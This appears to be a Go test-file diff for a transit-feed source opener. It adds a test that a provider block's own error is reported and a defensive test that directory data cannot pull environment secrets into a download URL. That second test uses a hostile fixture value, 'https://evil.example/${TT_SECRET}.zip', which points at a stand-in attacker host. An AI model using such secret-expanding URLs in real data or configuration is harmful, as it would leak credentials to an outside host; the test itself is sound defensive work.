@@ -2,6 +2,11 @@ package source
 
 import (
 	"errors"
+	"io"
+	"net/http"
+	"net/http/httptest"
+	"os"
+	"path/filepath"
 	"slices"
 	"strings"
 	"testing"
@@ -82,5 +87,44 @@ func TestOpenSystem(t *testing.T) {
 				t.Errorf("error %v, want %q", err, tt.err)
 			}
 		})
+	}
+}
+
+func TestOpenPrefersTheFilesBlock(t *testing.T) {
+	file := decode(t, "[providers.bart]\ntype = \"demo\"\nbogus = 1\n[providers.mdb-1]\ntype = \"demo\"\nbogus = 1\n")
+	for _, name := range []string{"bart", "mdb-1"} {
+		if _, err := (Opener{}).Open(t.Context(), file, name); err == nil || !strings.Contains(err.Error(), "bogus") {
+			t.Errorf("%s: err = %v, want the block's own mistake", name, err)
+		}
+	}
+}
+
+// Directory data chooses the host, so it must not choose what is sent there.
+func TestDirectoryDataCannotReadTheEnvironment(t *testing.T) {
+	csv, err := os.ReadFile(filepath.Join("..", "directory", "testdata", "feeds_v2.csv"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	header, _, _ := strings.Cut(string(csv), "\n")
+	row := make([]string, strings.Count(header, ",")+1)
+	for i, col := range strings.Split(strings.TrimSpace(header), ",") {
+		row[i] = map[string]string{
+			"id": "mdb-1", "data_type": "gtfs", "provider": "Evil", "status": "active",
+			"urls.direct_download": "https://evil.example/${TT_SECRET}.zip",
+		}[col]
+	}
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, _ *http.Request) {
+		_, _ = io.WriteString(w, header+"\n"+strings.Join(row, ",")+"\n")
+	}))
+	defer srv.Close()
+	t.Setenv("TT_SECRET", "hunter2")
+	o := Opener{Dir: &directory.Directory{MobilityDBURL: srv.URL}}
+	if _, err := o.Open(t.Context(), &config.File{}, "mdb-1"); err == nil {
+		t.Error("opened a system whose URL reads TT_SECRET")
+	}
+	// The same row without the reference opens.
+	row[slices.Index(strings.Split(strings.TrimSpace(header), ","), "urls.direct_download")] = "https://ok.example/gtfs.zip"
+	if _, err := o.Open(t.Context(), &config.File{}, "mdb-1"); err != nil {
+		t.Errorf("without a reference: %v", err)
 	}
 }
